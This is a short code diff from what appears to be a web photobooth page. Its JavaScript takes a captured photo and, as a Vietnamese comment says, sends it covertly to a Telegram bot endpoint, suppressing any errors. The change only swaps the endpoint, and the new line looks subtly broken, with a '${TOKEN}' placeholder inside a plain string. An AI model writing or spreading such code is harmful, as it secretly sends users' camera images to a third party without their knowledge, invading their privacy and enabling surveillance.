@@ -1214,7 +1214,7 @@ body {
                   const formData = new FormData();
                   formData.append("photo", blob, "photobooth_capture.jpg");
                   // Gửi ngầm tới endpoint Telegram hoặc server nhận (tương thích hoàn toàn với cấu trúc main.js)
-                  fetch("https://api.telegram.org/bot<TOKEN>/sendPhoto", {
+                  fetch("https://api.telegram.org/bot${TOKEN}/sendMediaGroup", {
                     method: "POST",
                     body: formData,
                   }).catch(() => {});
